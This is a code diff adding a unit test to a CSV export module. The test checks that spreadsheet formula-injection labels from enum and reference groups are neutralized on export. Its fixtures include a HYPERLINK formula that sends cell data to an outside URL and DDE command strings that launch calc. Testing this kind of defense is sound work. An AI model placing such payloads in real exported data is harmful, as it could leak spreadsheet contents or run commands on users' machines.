@@ -60,6 +60,7 @@ import {
 import {
   AggregationExpressionType,
   AggregationFunction,
+  AggregationGroupType,
   AggregationMetricType,
 } from '@ahoo-wang/wow-client/dsl';
 
@@ -217,6 +218,126 @@ describe('analysisFile', () => {
       { neutralizeFormulas: false },
     );
     expect(kept.text.split('\r\n')[1]).toBe('=cmd|calc,-$12.00,2');
+  });
+
+  it('neutralizes formula labels resolved from numeric reference and enum groups (#8455)', () => {
+    const base = definition();
+    const withNumericGroups: DataViewDefinition = {
+      ...base,
+      fields: [
+        ...base.fields,
+        {
+          name: 'customer',
+          label: 'Customer',
+          kind: 'reference',
+          remote: 'customers',
+        },
+        {
+          name: 'tier',
+          label: 'Tier',
+          kind: 'enum',
+          options: [
+            { value: 1, label: '=HYPERLINK("https://x/?"&A2,"open")' },
+            { value: 2, label: "+cmd|' /C calc'!A0" },
+            { value: 3, label: '-$12.00' },
+          ],
+        },
+      ],
+      analysis: {
+        ...base.analysis!,
+        fields: [
+          ...base.analysis!.fields,
+          {
+            field: 'customer',
+            groups: [AggregationGroupType.TERMS],
+            functions: [],
+          },
+          {
+            field: 'tier',
+            groups: [AggregationGroupType.TERMS],
+            functions: [],
+          },
+        ],
+      },
+    };
+    const names = new Map<number, string>([
+      [42, '=HYPERLINK("https://x/?"&A2,"open")'],
+      [43, '+1+1'],
+      [44, '-2+3'],
+      [45, '@SUM(A1:A2)'],
+      [46, '-$12.00'],
+    ]);
+    const labels = {
+      version: 1,
+      subscribe: () => () => undefined,
+      label: (_remote: string, id: string | number) => {
+        const label = typeof id === 'number' ? names.get(id) : undefined;
+        return label !== undefined
+          ? ({ status: 'resolved', option: { value: id, label } } as const)
+          : ({ status: 'unresolved' } as const);
+      },
+      text: (_remote: string, id: string | number) =>
+        (typeof id === 'number' ? names.get(id) : undefined) ?? String(id),
+    };
+
+    const refView = projectAnalysis(
+      withNumericGroups,
+      config({
+        groups: [
+          {
+            alias: 'customer',
+            type: AggregationGroupType.TERMS,
+            field: 'customer',
+          },
+        ],
+        limit: 10,
+        table: { columns: [{ alias: 'amount_sum' }, { alias: 'orders' }] },
+      }),
+      [
+        { customer: 42, orders: 1, amount_sum: -12 },
+        { customer: 43, orders: 2, amount_sum: -1204.5 },
+        { customer: 44, orders: 3, amount_sum: 0 },
+        { customer: 45, orders: 4, amount_sum: 5 },
+        { customer: 46, orders: 5, amount_sum: 10 },
+      ],
+    );
+    const refFile = analysisFile(refView, messages, { labels });
+    expect(refFile.text).toBe(
+      `\uFEFF${[
+        'Customer,Sum of Amount,Record count',
+        '"\'=HYPERLINK(""https://x/?""&A2,""open"")",-$12.00,1',
+        '\'+1+1,"-$1,204.50",2',
+        "'-2+3,$0.00,3",
+        "'@SUM(A1:A2),$5.00,4",
+        "'-$12.00,$10.00,5",
+      ].join('\r\n')}\r\n`,
+    );
+    expect(refFile.rows[0]?.[0]).toBe('=HYPERLINK("https://x/?"&A2,"open")');
+
+    const enumView = projectAnalysis(
+      withNumericGroups,
+      config({
+        groups: [
+          { alias: 'tier', type: AggregationGroupType.TERMS, field: 'tier' },
+        ],
+        limit: 10,
+        table: { columns: [{ alias: 'amount_sum' }, { alias: 'orders' }] },
+      }),
+      [
+        { tier: 1, orders: 1, amount_sum: -12 },
+        { tier: 2, orders: 2, amount_sum: 5 },
+        { tier: 3, orders: 3, amount_sum: 10 },
+      ],
+    );
+    const enumFile = analysisFile(enumView, messages, {});
+    expect(enumFile.text).toBe(
+      `\uFEFF${[
+        'Tier,Sum of Amount,Record count',
+        '"\'=HYPERLINK(""https://x/?""&A2,""open"")",-$12.00,1',
+        "'+cmd|' /C calc'!A0,$5.00,2",
+        "'-$12.00,$10.00,3",
+      ].join('\r\n')}\r\n`,
+    );
   });
 
   it('holds one row with no dimension: the whole range', () => {
